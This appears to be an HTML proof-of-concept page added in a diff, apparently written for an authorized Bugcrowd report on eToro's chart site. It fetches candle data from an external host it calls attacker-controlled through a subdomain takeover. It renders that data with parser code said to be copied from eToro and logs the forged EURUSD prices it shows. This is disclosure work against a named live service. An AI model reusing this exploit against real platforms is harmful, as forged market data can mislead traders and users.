@@ -1,0 +1,109 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>eToro Charts — Data-Integrity PoC (ImranHudaA / Bugcrowd)</title>
+<style>
+  body{font:14px/1.5 -apple-system,Segoe UI,Roboto,sans-serif;background:#0e1117;color:#e6edf3;margin:0;padding:24px}
+  h1{font-size:18px} .muted{color:#8b949e} code{background:#161b22;padding:1px 5px;border-radius:4px}
+  #wrap{max-width:980px;margin:auto} canvas{background:#0b0e14;border:1px solid #30363d;border-radius:8px;width:100%}
+  .tag{display:inline-block;background:#8957e5;color:#fff;padding:2px 8px;border-radius:4px;font-size:12px}
+  .banner{background:#161b22;border:1px solid #30363d;border-radius:8px;padding:12px 16px;margin:12px 0}
+  b.bad{color:#ff7b72}
+</style>
+</head>
+<body>
+<div id="wrap">
+  <h1>eToro Charts — Market-Data Integrity PoC <span class="tag">authorized Bugcrowd test</span></h1>
+  <p class="muted">This page replicates <b>the exact code path</b> that <code>https://charts.etoro.com</code> executes
+  when <code>Analytics.environment</code> is <code>development</code> or <code>qa</code>. It fetches the candle &amp;
+  metadata feed from the attacker-controlled host and renders it — proving full control of the financial data shown to a victim.
+  Open the browser <b>Console</b> for the PoC output.</p>
+  <div class="banner" id="status">Loading attacker-controlled feed…</div>
+  <canvas id="c" width="940" height="380"></canvas>
+  <p class="muted" id="legend"></p>
+</div>
+<script>
+/* ============================================================================
+ * Verbatim logic copied from https://charts.etoro.com/ (inline <script> in index.html)
+ * --------------------------------------------------------------------------
+ * Lines ~518-533: environment is forced to "development"/"qa" on any non-prod host,
+ *                 via ?environment=, file://, 127.0.0.1, or a "qa-charts" hostname.
+ * Lines  589-593: in dev/qa the data source is SWITCHED to the external white-label host.
+ * Lines  706-737: convertEtoroJSONResults() — how the candle JSON becomes the chart dataSet.
+ * ==========================================================================*/
+
+// --- eToro index.html lines 589-593 (dev/qa branch) ---
+var etoroQuoteURL = "https://etoroquotes.whitelabelstockcharts.com/candles/desc.json/";   // attacker-controlled
+var metaDataURL   = "https://etoroquotes.whitelabelstockcharts.com/candles/metadata.json/"; // attacker-controlled
+// (eToro hardcodes http://; the host 308-redirects to https. We use https directly so the
+//  PoC also runs from an https context without mixed-content noise.)
+
+// --- eToro index.html line 826-861: the feed builds this URL for EURUSD(id=1), daily, 1000 ticks ---
+var INTERVAL = "OneDay", TICKS = 1000, INSTRUMENT_ID = 1;
+var url = etoroQuoteURL + INTERVAL + "/" + TICKS + "/" + INSTRUMENT_ID;
+
+// --- eToro index.html lines 706-737: VERBATIM parser ---
+function etoroDate(str){
+  var y=parseInt(str.substring(0,4),10),mo=parseInt(str.substring(5,7),10),da=parseInt(str.substring(8,10),10);
+  var dt=new Date(); dt.setFullYear(y); dt.setDate(1); dt.setMonth(mo-1); dt.setDate(da); return dt;
+}
+function convertEtoroJSONResults(obj){
+  if(!obj.Candles) return {error:"Symbol Not Found"};
+  if(obj.Candles.length==0 || !obj.Candles[0].Candles) return {error:"No data to display"};
+  var arr=obj.Candles[0].Candles, quotes=[];
+  for(var i=0;i<arr.length;i++){
+    var q=arr[i];
+    quotes.push({Date:q.FromDate, Open:parseFloat(q.Open), High:parseFloat(q.High),
+                 Low:parseFloat(q.Low), Close:parseFloat(q.Close)});
+  }
+  quotes.reverse();                       // eToro: "Convert from descending order"
+  return {quotes:quotes, instrumentID:obj.Candles[0].InstrumentId};
+}
+
+// --- eToro uses STX.postAjax (XMLHttpRequest). Same thing here. ---
+function get(u, cb){ var x=new XMLHttpRequest(); x.open("GET",u,true);
+  x.onreadystatechange=function(){ if(x.readyState==4) cb(x.status, x.responseText); }; x.send(); }
+
+get(url, function(status, response){
+  if(status!=200){ document.getElementById('status').innerHTML="feed error "+status; return; }
+  var obj = JSON.parse(response);                 // eToro index.html line 783
+  var parsed = convertEtoroJSONResults(obj);      // eToro index.html line 784
+  var q = parsed.quotes;
+
+  // ===== PoC OUTPUT TO CONSOLE (per eToro request: no alert) =====
+  console.log("%c[eToro Charts Data-Integrity PoC — ImranHudaA]","color:#8957e5;font-weight:bold");
+  console.log("Rendered candle data ORIGIN :", "https://etoroquotes.whitelabelstockcharts.com  (attacker-controlled subdomain takeover)");
+  console.log("Instrument                  :", "EURUSD (id "+parsed.instrumentID+")  interval="+INTERVAL);
+  console.log("Total candles injected      :", q.length);
+  console.log("Newest candle (ATTACKER-SET):", q[q.length-1]);
+  console.log("  -> A live, eToro-trusted EURUSD close of "+q[q.length-1].Close+" is fabricated. Real EURUSD ~1.05-1.12.");
+  console.log("Full injected series        :", q);
+
+  // visualise so the manipulation is undeniable
+  draw(q);
+  var newest=q[q.length-1];
+  document.getElementById('status').innerHTML =
+    'Chart below is 100% attacker-supplied. Newest EURUSD close forced to <b class="bad">'+newest.Close+
+    '</b> from the hijacked host — eToro’s code consumed it without any integrity/signature/origin check.';
+  document.getElementById('legend').textContent =
+    "Origin: https://etoroquotes.whitelabelstockcharts.com  •  "+q.length+" candles  •  open DevTools Console for the structured PoC log.";
+});
+
+function draw(q){
+  var cv=document.getElementById('c'), g=cv.getContext('2d'), W=cv.width,H=cv.height,pad=40;
+  var hi=Math.max.apply(0,q.map(function(x){return x.High})), lo=Math.min.apply(0,q.map(function(x){return x.Low}));
+  var sx=(W-2*pad)/q.length, sy=(H-2*pad)/(hi-lo||1);
+  function Y(v){return H-pad-(v-lo)*sy;}
+  g.strokeStyle="#30363d"; g.strokeRect(pad,pad,W-2*pad,H-2*pad);
+  q.forEach(function(c,i){
+    var x=pad+i*sx+sx/2, up=c.Close>=c.Open; g.strokeStyle=g.fillStyle=up?"#3fb950":"#ff7b72";
+    g.beginPath(); g.moveTo(x,Y(c.High)); g.lineTo(x,Y(c.Low)); g.stroke();
+    var oY=Y(c.Open),cY=Y(c.Close); g.fillRect(x-Math.max(1,sx*0.3),Math.min(oY,cY),Math.max(2,sx*0.6),Math.max(1,Math.abs(cY-oY)));
+  });
+  g.fillStyle="#e6edf3"; g.font="12px sans-serif";
+  g.fillText(hi.toFixed(4),4,Y(hi)+4); g.fillText(lo.toFixed(4),4,Y(lo)+4);
+}
+</script>
+</body>
+</html>
